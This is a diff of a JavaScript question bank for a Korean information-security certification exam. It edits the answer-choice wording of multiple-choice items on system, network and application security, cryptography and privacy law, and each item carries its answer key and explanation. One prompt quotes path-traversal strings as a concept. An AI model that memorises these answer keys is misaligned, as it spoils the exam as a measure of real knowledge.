@@ -1786,11 +1786,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "스택이나 힙과 같은 데이터 저장 영역에서 악성 셸코드가 실행되는 것을 하드웨어(CPU) 및 OS 차원에서 차단하는 메모리 보호 기법은?",
       "choices": [
-        "ASLR (Address Space Layout Randomization)",
-        "SafeSEH",
-        "Shadow Stack",
+        "ASLR (주소 공간 배치 무작위화)",
+        "SafeSEH (구조적 예외 처리 보호)",
+        "Shadow Stack (그림자 스택)",
         "Stack Canary (스택 카나리)",
-        "DEP / NX (Data Execution Prevention)"
+        "DEP / NX (실행 방지)"
       ],
       "answer": 5,
       "explanation": "DEP/NX(Data Execution Prevention)는 데이터 영역(Stack/Heap)에 실행(Execute) 권한을 제거하여 셸코드 실행을 원천 차단합니다. ASLR은 메모리 주소를 난수화하는 기술입니다."
@@ -2007,11 +2007,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "TCP 스텔스 스캔(Stealth Scan) 중 포트가 열려 있을 때는 응답이 없고, 닫혀 있을 때만 대상 서버로부터 RST/ACK 패킷이 회신되는 스캔 기법의 조합은?",
       "choices": [
-        "UDP 스캔",
+        "UDP 스캔 (비연결형)",
         "TCP SYN(Half-Open) 스캔",
-        "FIN 스캔, Null 스캔, Xmas 스캔",
+        "FIN·Null·Xmas 스캔",
         "TCP Connect 스캔",
-        "ACK 스캔"
+        "ACK 스캔 (방화벽 룰 탐지)"
       ],
       "answer": 3,
       "explanation": "FIN, Null, Xmas 스캔은 RFC 793 규약에 따라 열린 포트는 비정상 패킷을 무시(Drop)하여 무응답이고, 닫힌 포트는 RST/ACK를 응답하는 특성을 이용합니다."
@@ -2025,7 +2025,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "로컬 네트워크(LAN) 상에서 IP 주소와 MAC 주소 간의 바인딩 테이블을 위조하여 패킷을 가로채는 공격(ARP Spoofing)에 대한 가장 효과적인 대응 방안은?",
       "choices": [
         "DNSSEC 적용",
-        "정적(Static) ARP 테이블 설정",
+        "정적 ARP 테이블 설정",
         "방화벽 도입",
         "NAT 설정",
         "라우터 Hop 수 증가"
@@ -2058,11 +2058,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "HTTP 헤더의 끝을 알리는 개행문자(\\r\\n\\r\\n)를 완성하지 않고 불완전한 헤더를 주기적으로 찔끔 전송하여 웹 서버의 연결 커넥션을 장시간 고갈시키는 공격은?",
       "choices": [
-        "Hulk DoS",
-        "Slow HTTP Read DoS",
-        "HTTP GET Flooding",
-        "Slow HTTP Header DoS (Slowloris)",
-        "Slow HTTP POST DoS (RUDY)"
+        "Hulk DoS (대량 GET 요청)",
+        "Slow HTTP Read DoS (수신 지연)",
+        "HTTP GET Flooding (대량 요청 폭주)",
+        "Slowloris (헤더 미완성 전송)",
+        "RUDY (본문 지연 전송)"
       ],
       "answer": 4,
       "explanation": "Slowloris(Slow HTTP Header DoS)는 HTTP 요청 헤더의 끝을 닫지 않고 일정 시간마다 불필요한 헤더 라인을 추가 전송하여 연결을 독점하는 L7 저대역폭 공격입니다."
@@ -2109,11 +2109,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "웹 애플리케이션에서 사용자의 입력값을 검증하지 않고 SQL 쿼리문에 직접 결합할 때 발생하는 SQL 인젝션(Injection)의 가장 근본적인 시큐어코딩 방어 대책은?",
       "choices": [
-        "웹 방화벽(WAF) 단독 의존",
-        "GET 대신 POST 메소드 사용",
-        "파라미터화된 쿼리 (PreparedStatement) 및 바인딩 변수 사용",
-        "에러 메시지 상세 출력",
-        "정규표현식을 통한 특수문자 치환"
+        "웹 방화벽(WAF)에만 단독 의존",
+        "GET 대신 POST 메소드를 사용",
+        "파라미터화된 쿼리와 바인딩 사용",
+        "에러 메시지를 상세히 출력해 원인 파악",
+        "정규표현식으로 특수문자를 모두 제거"
       ],
       "answer": 3,
       "explanation": "SQL 인젝션 방어의 최우선 안전수칙은 정적 컴파일된 PreparedStatement를 사용하여 사용자 입력을 단순 데이터 리터럴(Parameter)로만 처리하는 것입니다."
@@ -2129,7 +2129,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "CSRF",
         "Reflected XSS",
         "Clickjacking",
-        "Stored (Persistent) XSS",
+        "Stored XSS",
         "DOM-based XSS"
       ],
       "answer": 4,
@@ -2163,7 +2163,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "XSS",
         "Directory Traversal",
         "SSRF",
-        "CSRF (Cross-Site Request Forgery)",
+        "CSRF",
         "File Inclusion"
       ],
       "answer": 4,
@@ -2177,7 +2177,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "공격자가 웹 애플리케이션 취약점을 이용해 웹 서버가 내부 인트라넷 시스템(메타데이터 API, 내부 DB 등)으로 비인가 HTTP 요청을 전송하도록 강제하는 서버사이드 취약점은?",
       "choices": [
-        "SSRF (Server-Side Request Forgery)",
+        "SSRF",
         "SSTI",
         "CSRF",
         "Insecure Deserialization",
@@ -2213,7 +2213,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "S/MIME",
         "PGP",
-        "DKIM (DomainKeys Identified Mail)",
+        "DKIM",
         "SPF",
         "DMARC"
       ],
@@ -2247,7 +2247,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "XPATH Injection",
         "Buffer Overflow",
-        "XXE (XML External Entity)",
+        "XXE",
         "Format String",
         "LDAP Injection"
       ],
@@ -2279,10 +2279,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "블록 암호화 알고리즘의 운영 모드 중 동일한 평문 블록이 항상 동일한 암호문 블록을 생성하므로 기밀성이 낮아 일반 데이터 암호화에 권장되지 않는 모드는?",
       "choices": [
-        "CFB 모드",
+        "CFB (Cipher Feedback) 모드",
         "ECB (Electronic Codebook) 모드",
         "CBC (Cipher Block Chaining) 모드",
-        "OFB 모드",
+        "OFB (Output Feedback) 모드",
         "CTR (Counter) 모드"
       ],
       "answer": 2,
@@ -2296,11 +2296,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "다중 보안 레벨 환경에서 군사적 기밀성을 보장하기 위해 고안된 모델로, 'No Read Up (단순 보안 속성)'과 'No Write Down (*-속성)'을 정의한 접근통제 모델은?",
       "choices": [
-        "비바 (Biba) 모델",
+        "비바(Biba) 무결성 모델",
         "만리장성 (Chinese Wall) 모델",
-        "RBAC 모델",
+        "RBAC (역할 기반 접근통제) 모델",
         "클락-윌슨 (Clark-Wilson) 모델",
-        "벨-라파둘라 (Bell-LaPadula, BLP) 모델"
+        "벨-라파둘라(BLP) 모델"
       ],
       "answer": 5,
       "explanation": "BLP 모델은 기밀성을 최우선으로 하여 상위 보안 레벨의 문서를 읽을 수 없고(No Read Up), 하위 보안 레벨로 기밀을 기록할 수 없습니다(No Write Down)."
@@ -2317,7 +2317,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "EST",
         "LDAP",
         "CMP",
-        "OCSP (Online Certificate Status Protocol)"
+        "OCSP"
       ],
       "answer": 5,
       "explanation": "OCSP는 클라이언트가 인증서 시리얼 넘버를 질의하면 실시간으로 해당 인증서의 유효/폐지 여부를 응답하는 경량 프로토콜입니다."
@@ -2383,7 +2383,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "디지털 서명",
         "은닉 서명",
-        "전자봉투 (Digital Envelope)",
+        "전자봉투",
         "영지식 증명",
         "블라인드 서명"
       ],
@@ -2415,11 +2415,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "사용자 인증 요소 중 지식 기반(Knowledge), 소유 기반(Possession), 생체 기반(Inherence)의 3대 요인 중 서로 다른 2개 이상의 요소를 조합하는 인증 방식은?",
       "choices": [
-        "Kerberos",
+        "Kerberos (티켓 기반 인증)",
         "SSO (Single Sign-On)",
-        "OAuth 2.0",
-        "OpenID Connect",
-        "MFA (Multi-Factor Authentication)"
+        "OAuth 2.0 (인가 프레임워크)",
+        "OpenID Connect (신원 연동)",
+        "MFA (다중 요소 인증)"
       ],
       "answer": 5,
       "explanation": "MFA(다중 요소 인증)는 알고 있는 것(PW), 가지고 있는 것(OTP/스마트폰), 고유한 것(지문/홍채) 중 2가지 이상의 서로 다른 팩터를 결합해 인증합니다."
@@ -2432,7 +2432,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "금융 및 컨설팅 분야에서 이해관계 상충(Conflict of Interest)을 방지하기 위해 이전에 접근했던 데이터군에 따라 다른 데이터군에 대한 접근을 동적으로 차단하는 모델은?",
       "choices": [
-        "만리장성 (Chinese Wall / Brewer-Nash) 모델",
+        "만리장성 모델",
         "MAC 모델",
         "BLP 모델",
         "Biba 모델",
@@ -2587,7 +2587,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "CPO가 서면으로 승인한 경우",
         "위험도 분석 결과 암호화 미적용 시에도 영향이 미미한 경우",
-        "주민등록번호는 내부망이라 할지라도 예외 없이 반드시 100% 암호화하여야 한다.",
+        "주민등록번호는 내부망에서도 예외 없이 암호화해야 한다.",
         "비밀번호를 일방향 암호화한 경우",
         "주민등록번호를 암호화하여 저장하는 경우"
       ],
@@ -2653,11 +2653,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "윈도우 NTFS 파일 시스템의 특성을 악용하여 하나의 파일 안에 숨은 데이터 스트림을 생성하고 백도어나 실행 파일을 은닉하는 기법은?",
       "choices": [
-        "Volume Shadow Copy",
+        "Volume Shadow Copy (볼륨 섀도 복사본)",
         "Alternate Data Streams (ADS)",
-        "Slack Space 주입",
-        "MFT 은닉",
-        "EFS 암호화"
+        "Slack Space 주입 (슬랙 공간)",
+        "MFT 은닉 (마스터 파일 테이블)",
+        "EFS 암호화 (파일 시스템 암호화)"
       ],
       "answer": 2,
       "explanation": "NTFS의 ADS(대체 데이터 스트림)는 'filename.txt:hidden.exe' 형태로 메인 파일 뒤에 숨겨진 스트림을 생성할 수 있어 탐지를 우회하는 악성코드 은닉에 자주 쓰입니다."
@@ -2721,7 +2721,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "윈도우 로그온 과정에서 패스워드 해시값을 직접 크랙하지 않고 메모리(lsass.exe)에서 추출한 NTLM 해시값을 그대로 인증 서버에 전송하여 세션을 획득하는 공격은?",
       "choices": [
-        "Pass-the-Hash (PtH)",
+        "Pass-the-Hash",
         "Silver Ticket",
         "Kerberoasting",
         "Overpass-the-Hash",
@@ -2738,11 +2738,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "리눅스에서 프로세스가 chroot 탈출(Breakout)을 수행할 수 있는 원인으로 가장 올바른 것은?",
       "choices": [
-        "SELinux가 Enforcing 모드일 때",
+        "SELinux가 Enforcing 모드로 동작할 때",
         "파일 시스템이 read-only로 마운트되어 있을 때",
-        "프로세스에 SetUID가 제거되어 있을 때",
-        "프로세스가 root 권한을 보유하고 있고 새 디렉토리로 이동한 후 상위 디렉토리(..)를 지속 참조할 때",
-        "디렉토리에 Sticky bit가 설정되어 있을 때"
+        "프로세스에서 SetUID 권한이 제거되어 있을 때",
+        "root 권한 프로세스가 새 디렉토리로 이동한 뒤 상위 디렉토리를 참조할 때",
+        "디렉토리에 Sticky bit가 적용되어 있을 때"
       ],
       "answer": 4,
       "explanation": "chroot 환경에서 root 권한을 가진 프로세스는 chroot를 재호출하거나 열려 있는 파일 디스크립터(fchdir)를 통해 감옥(jail) 외부로 탈출할 수 있습니다."
@@ -2790,7 +2790,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "스위치 환경에서 스위치의 MAC Address Table(CAM Table)을 무작위 가짜 MAC 주소로 고갈시켜 스위치가 허브처럼 모든 포트로 패킷을 플러딩(Flooding)하게 유도하는 스니핑 공격은?",
       "choices": [
         "DHCP Starvation",
-        "Switch Jamming (MAC Flooding)",
+        "Switch Jamming",
         "ICMP Redirect",
         "VLAN Hopping",
         "ARP Redirect"
@@ -2826,7 +2826,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "패킷 필터링 라우터",
         "하이브리드 방화벽",
         "스크린드 호스트 게이트웨이",
-        "스크린드 서브넷 게이트웨이 (Screened Subnet Gateway)",
+        "스크린드 서브넷 게이트웨이",
         "듀얼 홈드 게이트웨이"
       ],
       "answer": 4,
@@ -2841,10 +2841,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "DNS 캐시 포이즈닝(Cache Poisoning) 공격을 어렵게 만들기 위해 DNS 재귀 질의 시 트랜잭션 ID(TXID)와 함께 출발지 포트(Source Port)를 무작위로 변경하는 기술은?",
       "choices": [
         "Source Port Randomization",
-        "Anycast DNS",
-        "EDNS0",
-        "DNSSEC",
-        "Split DNS"
+        "Anycast DNS (다중 서버 응답)",
+        "EDNS0 (DNS 메시지 확장)",
+        "DNSSEC (응답 서명 검증)",
+        "Split DNS (내부·외부 분리 운영)"
       ],
       "answer": 1,
       "explanation": "소스 포트 무작위화(Kaminsky 공격 방어책)는 TXID 16비트 외에 포트 16비트를 무작위화하여 공격자의 위조 응답 적중 확률을 극도로 낮춥니다."
@@ -2878,7 +2878,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "BGPsec",
         "X.509 CRL",
         "AS-PATH",
-        "ROA (Route Origin Authorization)"
+        "ROA"
       ],
       "answer": 5,
       "explanation": "ROA는 특정 AS(자율시스템) 번호가 해당 IP 프리픽스를 광고할 정당한 권한이 있음을 암호학적으로 서명 증명하는 RPKI 핵심 객체입니다."
@@ -2912,7 +2912,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "SYN Flood",
         "Smurf",
         "Slowloris",
-        "DRDoS (Distributed Reflection Denial of Service)"
+        "DRDoS"
       ],
       "answer": 5,
       "explanation": "DRDoS(분산 반사 서비스 거부) 공격은 출발지 IP를 희생자로 위조하여 전 세계 개방형 반사 서버(DNS, NTP, SNMP, Memcached 등)로 질의하여 증폭 트래픽을 집중시킵니다."
@@ -2925,7 +2925,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "IPSec 통신에서 양단 간 보안 정책(SP)을 협상하고 암호화 키를 자동으로 생성·교환 및 갱신하기 위해 UDP 500 포트를 사용하는 키 관리 프로토콜은?",
       "choices": [
-        "IKE (Internet Key Exchange)",
+        "IKE",
         "ISAKMP",
         "Diffie-Hellman",
         "RADIUS",
@@ -2942,7 +2942,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "네트워크 장비의 포트 미러링(Port Mirroring / SPAN) 기술을 통해 트래픽을 수집하여 시그니처 패턴과 일치 여부를 수동적으로 분석하는 침입탐지시스템(IDS) 구축 방식은?",
       "choices": [
-        "Out-of-Path (Promiscuous) 방식",
+        "Out-of-Path 방식",
         "Dual-homed 방식",
         "Host-based 방식",
         "In-Line 방식",
@@ -2976,7 +2976,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "공격자가 서버에 요청을 전송할 때 URL 파라미터에 '../' 또는 인코딩된 '%2e%2e%2f' 문자열을 입력하여 웹 루트 상위의 시스템 파일에 무단 접근하는 취약점은?",
       "choices": [
-        "Path Traversal (Directory Traversal)",
+        "Path Traversal (경로 조작)",
         "Command Injection",
         "Remote File Inclusion (RFI)",
         "Open Redirect",
@@ -2997,7 +2997,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "Access-Control-Allow-Headers: Content-Type",
         "Access-Control-Allow-Origin: https://trust.com",
         "Access-Control-Max-Age: 3600",
-        "Access-Control-Allow-Origin: * 및 Access-Control-Allow-Credentials: true"
+        "Access-Control-Allow-Origin: * 및 Allow-Credentials: true"
       ],
       "answer": 5,
       "explanation": "모든 오리진(*)을 허용하면서 인증 쿠키 전송(Allow-Credentials: true)을 허용하는 설정은 표준 브라우저에서 차단되거나 심각한 정보 유출 통로가 됩니다."
@@ -3027,7 +3027,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "전자상거래 전자지불 프로토콜 SET(Secure Electronic Transaction)에서 고객의 주문 정보는 상점에게만 보이고 계좌/카드 결제 정보는 카드사에게만 보이도록 보장하는 암호 기술은?",
       "choices": [
-        "이중 서명 (Dual Signature)",
+        "이중 서명",
         "임계 서명",
         "다자간 서명",
         "전자봉투",
@@ -3046,7 +3046,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "final 키워드 적용",
         "불변 객체(Immutable Object) 사용",
-        "인스턴스 변수(멤버 변수)에 상태값 및 사용자 세션 정보 저장",
+        "인스턴스 변수(멤버 변수)에 세션 정보 저장",
         "지역 변수(Local Variable) 사용",
         "ConcurrentHashMap 사용"
       ],
@@ -3063,7 +3063,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "View",
         "Stored Procedure",
-        "Trigger (트리거)",
+        "Trigger",
         "Cursor",
         "Index"
       ],
@@ -3095,7 +3095,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "웹사이트 내에서 허용된 스크립트 실행 출처, 이미지 및 스타일 로딩 위치를 엄격히 지정하여 XSS 및 데이터 주입 공격을 원천 완화하는 HTTP 헤더는?",
       "choices": [
-        "Content-Security-Policy (CSP)",
+        "Content-Security-Policy",
         "X-XSS-Protection",
         "Permissions-Policy",
         "Referrer-Policy",
@@ -3112,7 +3112,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "3과목: 애플리케이션 보안",
       "prompt": "OWASP Top 10(2021)에서 1위를 차지하며, 권한 없는 사용자가 URL 조작이나 객체 ID(IDOR) 변조를 통해 타인의 정보나 관리자 기능을 호출하는 취약점 카테고리는?",
       "choices": [
-        "Broken Access Control (취약한 접근 제어)",
+        "Broken Access Control",
         "Security Misconfiguration",
         "Cryptographic Failures",
         "Injection",
@@ -3131,7 +3131,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "OFB 모드",
         "CBC 모드",
-        "CTR (Counter) 모드",
+        "CTR 모드",
         "CFB 모드",
         "ECB 모드"
       ],
@@ -3148,7 +3148,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "격자 기반 문제 (Lattice)",
         "타원곡선 이산대수 문제 (ECDLP)",
-        "큰 수의 소인수분해 문제 (Prime Factorization)",
+        "큰 수의 소인수분해 문제",
         "이산대수 문제 (Discrete Logarithm)",
         "배낭 문제 (Knapsack)"
       ],
@@ -3166,7 +3166,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "제1 역상 저항성",
         "제2 역상 저항성",
         "압축성",
-        "충돌 저항성 (Collision Resistance)",
+        "충돌 저항성",
         "완전 역상 저항성"
       ],
       "answer": 4,
@@ -3184,7 +3184,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "*-속성",
         "상충 방지 규칙",
         "격자 규칙",
-        "잘 형성된 트랜잭션 (Well-formed Transaction)"
+        "잘 형성된 트랜잭션"
       ],
       "answer": 5,
       "explanation": "Clark-Wilson 모델은 상용 기업 환경의 무결성을 위해 '잘 형성된 트랜잭션(Well-formed Transaction)'과 직무 분리를 통해 데이터를 무단 수정하지 못하게 합니다."
@@ -3197,11 +3197,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "사전 공격(Dictionary Attack)이나 레인보우 테이블 공격을 무력화하기 위해 패스워드 해시 생성 시 랜덤한 솔트(Salt)를 추가하고 반복 해싱(Key Stretching)을 수행하는 표준 암호화 함수는?",
       "choices": [
-        "Base64",
-        "PBKDF2 / bcrypt / scrypt / Argon2",
-        "MD5",
-        "CRC32",
-        "SHA-1"
+        "Base64 (단순 인코딩)",
+        "PBKDF2·bcrypt·Argon2",
+        "MD5 (취약 해시)",
+        "CRC32 (무결성 검사)",
+        "SHA-1 (단순 해시)"
       ],
       "answer": 2,
       "explanation": "PBKDF2, bcrypt, Argon2 등은 솔트와 수천 번 이상의 반복 연산(키 스트레칭)을 적용하여 GPU를 통한 무차별 대입 공격을 방어합니다."
@@ -3214,11 +3214,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "전자서명의 3대 기능(무결성, 서명자 인증, 부인방지) 중 송신자가 메시지를 보낸 사실을 사후에 부인할 수 없도록 보장하는 기술적 원리는?",
       "choices": [
-        "송신자 본인만이 보유한 개인키(Private Key)로 서명값을 생성하기 때문",
-        "대칭키를 사용하기 때문",
-        "인증서가 평문으로 전송되기 때문",
-        "해시 함수가 복호화되기 때문",
-        "수신자의 공개키로 암호화하기 때문"
+        "송신자만이 보유한 개인키로 서명값을 생성하기 때문",
+        "대칭키를 사용해 함께 암호화하기 때문",
+        "인증서가 평문으로 전송되기 때문이다",
+        "해시 함수가 복호화되기 때문이다",
+        "수신자의 공개키로 암호화하기 때문이다"
       ],
       "answer": 1,
       "explanation": "부인방지(Non-repudiation)는 서명자가 비밀로 간직한 고유의 개인키로만 전자서명이 생성되며, 누구나 서명자의 공개키로 검증할 수 있기 때문에 성립합니다."
@@ -3231,10 +3231,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "4과목: 정보보안 일반",
       "prompt": "CBC 암호화 모드에서 이전 암호문 블록이 전송 중 1비트 에러가 발생했을 때 복호화 시 나타나는 에러 전파(Error Propagation) 현상으로 올바른 것은?",
       "choices": [
-        "이후의 모든 평문 블록이 영구적으로 복호화 불능 상태가 된다.",
-        "아무런 에러도 발생하지 않는다.",
+        "이후의 모든 평문 블록이 영구적으로 복호화 불가 상태가 된다.",
+        "아무런 에러도 발생하지 않는다고 보아야 한다.",
         "해당 블록의 1비트만 깨지고 다른 블록은 전혀 영향이 없다.",
-        "해당 암호 블록 전체가 깨지고, 다음 평문 블록의 동일한 1비트 위치에 에러가 전파된다.",
+        "해당 암호 블록 전체가 깨지고, 다음 평문 블록의 같은 위치에 에러가 전파된다.",
         "이전 블록 전체가 복호화 불능이 된다."
       ],
       "answer": 4,
@@ -3266,7 +3266,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "Diffie-Hellman 키 교환 프로토콜의 가장 치명적인 취약점으로, 공개 파라미터를 교환할 때 상대방의 신원을 검증하지 못해 발생하는 공격은?",
       "choices": [
         "타이밍 공격",
-        "중간자 공격 (Man-in-the-Middle Attack)",
+        "중간자 공격",
         "사전 대입 공격",
         "재전송 공격",
         "선택평문 공격"
@@ -3301,7 +3301,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "관련 매출액의 100분의 1 이하",
         "영업이익의 100분의 10 이하",
-        "전체 매출액의 100분의 3 이하 (위반행위와 관련 없는 매출액 제외 가능)",
+        "전체 매출액의 100분의 3 이하",
         "정액 5억 원 이하",
         "전체 매출액의 100분의 5 이하"
       ],
@@ -3368,7 +3368,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "정보통신망법상 침해사고가 발생했을 때 정보통신서비스 제공자가 과학기술정보통신부장관이나 한국인터넷진흥원(KISA)에 신고해야 하는 기한은?",
       "choices": [
         "72시간 이내",
-        "지체 없이 (발견 즉시)",
+        "지체 없이",
         "24시간 이내",
         "48시간 이내",
         "7일 이내"
@@ -3385,10 +3385,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "prompt": "개인정보 안전성 확보조치 기준에서 비밀번호의 작성 규칙으로 가장 올바른 것은?",
       "choices": [
         "특수문자 조합 여부와 무관하게 무조건 12자리 이상",
-        "숫자만으로 최소 6자리 이상",
-        "문자, 숫자 조합 시 최소 6자리 이상",
-        "생년월일이나 연속된 숫자 사용 권장",
-        "문자, 숫자, 특수문자 중 2종류 조합 시 최소 10자리 이상, 3종류 조합 시 최소 8자리 이상"
+        "숫자만으로 최소 6자리 이상이면 된다",
+        "문자와 숫자 조합 시 최소 6자리 이상",
+        "생년월일이나 연속된 숫자를 사용하도록 권장",
+        "2종류 조합 10자리 이상, 3종류 조합 8자리 이상"
       ],
       "answer": 5,
       "explanation": "안전성 확보조치 기준상 비밀번호는 2종류 조합 시 최소 10자리 이상, 3종류 이상 조합 시 최소 8자리 이상으로 설정해야 합니다."
@@ -3404,7 +3404,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "Mobile Site",
         "Hot Site",
         "Warm Site",
-        "Mirror Site (미러 사이트)",
+        "Mirror Site",
         "Cold Site"
       ],
       "answer": 4,
@@ -3472,7 +3472,7 @@ window.INFOSEC_WRITTEN_DATA = {
         "계정 만료 일자",
         "패스워드 최소 사용 기간(일수)",
         "패스워드 만료 경고 기간(일수)",
-        "최종 패스워드 변경 일자(1970-01-01 이후 일수)",
+        "최종 패스워드 변경 일자",
         "패스워드 최대 사용 기간(일수)"
       ],
       "answer": 4,
@@ -3503,11 +3503,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "다음 중 버퍼 오버플로우 공격을 방어하기 위해 바이너리 실행 시 스택, 힙, 라이브러리 등의 메모리 주소를 매번 무작위로 변경하여 배치하는 보호 기법은?",
       "choices": [
-        "DEP / NX (Data Execution Prevention)",
-        "SafeSEH",
-        "Stack Canary",
-        "RELRO (Relocation Read-Only)",
-        "ASLR (Address Space Layout Randomization)"
+        "DEP / NX (실행 방지)",
+        "SafeSEH (예외 처리 보호)",
+        "Stack Canary (스택 카나리)",
+        "RELRO (재배치 읽기 전용)",
+        "ASLR (주소 공간 배치 무작위화)"
       ],
       "answer": 5,
       "explanation": "ASLR은 프로그램이 메모리에 적재될 때마다 스택, 힙, 라이브러리 주소를 난수화하여 공격자가 고정된 셸코드나 라이브러리 함수(RTL) 주소를 점프하지 못하도록 차단하는 기법입니다."
@@ -3588,10 +3588,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "1과목: 시스템 보안",
       "prompt": "다음 중 레이스 컨디션(Race Condition / TOCTOU) 공격의 원인과 이를 방지하기 위한 보안 조치로 가장 적절한 것은?",
       "choices": [
-        "정수 오버플로우를 방지하기 위해 unsigned 변수 대신 signed 변수만 선언한다.",
-        "검사 시점(Time of Check)과 사용 시점(Time of Use) 사이의 시간 차이를 이용하므로, 임시 파일 생성 시 fstat(), open(O_CREAT|O_EXCL) 등을 사용하고 심볼릭 링크 생성을 통제한다.",
+        "정수 오버플로우를 막기 위해 unsigned 대신 signed 변수만 선언한다.",
+        "검사 시점과 사용 시점 사이의 시간 차이를 이용하므로, 임시 파일 생성 시 O_CREAT|O_EXCL 사용과 심볼릭 링크 통제로 방어한다",
         "동적 메모리 해제 후 재참조(Use-After-Free)를 방지하기 위해 free 후 NULL을 대입한다.",
-        "스택에 저장된 리턴 주소를 덮어쓰므로 스택 카나리를 주입한다.",
+        "스택의 리턴 주소를 덮어쓰므로 스택 카나리를 주입한다.",
         "포맷 스트링 취약점을 방지하기 위해 printf(str) 대신 printf(\"%s\", str)을 사용한다."
       ],
       "answer": 2,
@@ -3690,10 +3690,10 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "IPSec 프로토콜의 두 가지 세부 프로토콜인 AH(Authentication Header)와 ESP(Encapsulating Security Payload)에 대한 설명으로 가장 올바른 것은?",
       "choices": [
-        "AH는 기밀성을 제공하고, ESP는 기밀성을 제공하지 않는다.",
-        "AH는 인증, 무결성, 재전송 방지를 제공하지만 기밀성은 제공하지 않으며, ESP는 기밀성을 포함하여 인증과 무결성을 모두 제공할 수 있다.",
+        "AH가 기밀성을 제공하고 ESP는 기밀성을 제공하지 않는다.",
+        "AH는 인증·무결성·재전송 방지를 제공하나 기밀성은 없고, ESP는 기밀성까지 제공한다",
         "AH와 ESP는 모두 기본적으로 페이로드 암호화(기밀성)를 강제한다.",
-        "ESP는 전송 모드에서 IP 헤더 전체를 암호화한다.",
+        "ESP는 전송 모드에서 IP 헤더 전체를 암호화한다고 본다.",
         "AH는 NAT 환경(NAT-T)을 완벽하게 지원하지만 ESP는 지원하지 못한다."
       ],
       "answer": 2,
@@ -3707,11 +3707,11 @@ window.INFOSEC_WRITTEN_DATA = {
       "subject_name": "2과목: 네트워크 보안",
       "prompt": "DNS 캐시 포이즈닝(Cache Poisoning) 공격을 원천적으로 차단하기 위해 DNS 데이터에 공개키 기반의 전자서명을 적용하여 데이터 무결성을 보장하는 기술은?",
       "choices": [
-        "DNSSEC (DNS Security Extensions)",
-        "mTLS",
+        "DNSSEC (DNS 서명 검증)",
+        "mTLS (상호 인증)",
         "DoH (DNS over HTTPS)",
         "DoT (DNS over TLS)",
-        "BGPsec"
+        "BGPsec (경로 서명)"
       ],
       "answer": 1,
       "explanation": "DNSSEC는 공개키 암호화 방식을 활용해 DNS 응답 데이터(RRset)에 디지털 서명(RRSIG, DNSKEY, DS 레코드)을 첨부하여 위·변조 및 위조된 캐시 주입을 방어하는 확장 표준입니다."
@@ -3726,7 +3726,7 @@ window.INFOSEC_WRITTEN_DATA = {
       "choices": [
         "ARP Spoofing",
         "DNS Spoofing",
-        "Switch Jamming (MAC Flooding)",
+        "Switch Jamming",
         "ICMP Redirect",
         "DHCP Starvation"
       ],
